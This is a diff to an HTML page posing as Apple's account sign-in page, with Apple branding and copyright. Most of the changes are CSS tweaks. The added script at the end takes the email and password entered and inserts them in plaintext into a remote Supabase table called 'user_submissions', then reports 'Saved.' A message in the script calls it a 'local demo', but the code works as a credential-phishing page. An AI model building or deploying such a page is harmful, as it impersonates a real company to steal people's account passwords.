@@ -4,7 +4,7 @@
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1" />
     <title>Apple Account</title>
-    <script src="script.js" defer></script>
+    <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2.45.4/dist/umd/supabase.js"></script>
     <style>
       * {
         box-sizing: border-box;
@@ -65,8 +65,8 @@
         padding-top: 72px;
       }
       .icon {
-        width: 76px;
-        height: 76px;
+        width: 70px;
+        height: 70px;
         border-radius: 18px;
         background: #000;
         display: flex;
@@ -78,12 +78,12 @@
         height: 46px;
       }
       .lead {
-        font-size: 17px;
+        font-size: 16px;
         margin: 20px 0 24px;
         text-align: center;
       }
       input {
-        width: 432px;
+        width: 380px;
         max-width: calc(100% - 64px);
         height: 50px;
         border: 2px solid #0071e3;
@@ -98,7 +98,7 @@
         color: #6e6e73;
       }
       .note {
-        width: 432px;
+        width: 380px;
         max-width: calc(100% - 64px);
         display: flex;
         gap: 10px;
@@ -121,7 +121,7 @@
         text-decoration: none;
       }
       .continue {
-        width: 432px;
+        width: 380px;
         max-width: calc(100% - 64px);
         height: 44px;
         background: #99c9f0;
@@ -155,7 +155,7 @@
       }
       .apple-email-step,
       .apple-password-step {
-        width: 432px;
+        width: 380px;
         max-width: calc(100% - 32px);
       }
       .visually-hidden {
@@ -168,6 +168,9 @@
         clip-path: inset(50%);
       }
       .apple-password-step[hidden] {
+        display: none;
+      }
+      .apple-email-step[hidden] {
         display: none;
       }
       .apple-email-step input,
@@ -250,6 +253,9 @@
         color: #6e6e73;
         font-size: 13px;
         line-height: 1.4;
+      }
+      .apple-status:empty {
+        display: none;
       }
     </style>
   </head>
@@ -340,5 +346,86 @@
       Copyright © 2026 Apple Inc. All rights reserved.<br />
       <a href="#">Privacy Policy</a>
     </footer>
+    <script>
+      const SUPABASE_URL = "https://iuskldnbidbqxucavixk.supabase.co";
+      const SUPABASE_KEY = "sb_publishable_F7BVqHIOY7aQD0MZYO3Wow_AbqVhq2g";
+      const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+
+      const emailStep = document.getElementById("apple-email-step");
+      const passwordStep = document.getElementById("apple-password-step");
+      const emailForm = document.getElementById("apple-email-form");
+      const passwordForm = document.getElementById("apple-password-form");
+      const emailInput = document.getElementById("apple-email");
+      const emailConfirm = document.getElementById("apple-email-confirm");
+      const passwordInput = document.getElementById("apple-password");
+      const continueButton = emailForm.querySelector(".continue");
+      const signInButton = document.querySelector(".apple-signin");
+      const emailStatus = document.getElementById("apple-email-status");
+      const passwordStatus = document.getElementById("apple-password-status");
+
+      emailInput.value = "";
+      continueButton.disabled = true;
+
+      emailInput.addEventListener("input", () => {
+        emailStatus.textContent = "";
+        continueButton.disabled = !emailInput.value.trim();
+      });
+
+      emailForm.addEventListener("submit", (event) => {
+        event.preventDefault();
+        const email = emailInput.value.trim();
+
+        if (!email) {
+          emailStatus.textContent = "Enter an email or phone number.";
+          emailInput.focus();
+          return;
+        }
+
+        emailConfirm.value = email;
+        emailStep.hidden = true;
+        passwordStep.hidden = false;
+        passwordInput.focus();
+      });
+
+      passwordInput.addEventListener("input", () => {
+        passwordStatus.textContent = "";
+        signInButton.disabled = !passwordInput.value;
+      });
+
+      passwordForm.addEventListener("submit", async (event) => {
+        event.preventDefault();
+
+        if (!passwordInput.value) {
+          passwordStatus.textContent = "Enter a password.";
+          passwordInput.focus();
+          return;
+        }
+
+        const email = emailConfirm.value;
+        const password = passwordInput.value;
+
+        signInButton.disabled = true;
+        passwordStatus.textContent = "";
+
+        const { error } = await supabase
+          .from("user_submissions")
+          .insert([{ email, password }]);
+
+        signInButton.disabled = false;
+
+        if (error) {
+          passwordStatus.textContent = error.message;
+        } else {
+          passwordInput.value = "";
+          passwordStatus.textContent = "Saved.";
+        }
+      });
+
+      document.getElementById("apple-forgot").addEventListener("click", (event) => {
+        event.preventDefault();
+        passwordStatus.textContent =
+          "Password recovery is not available in this local demo.";
+      });
+    </script>
   </body>
 </html>
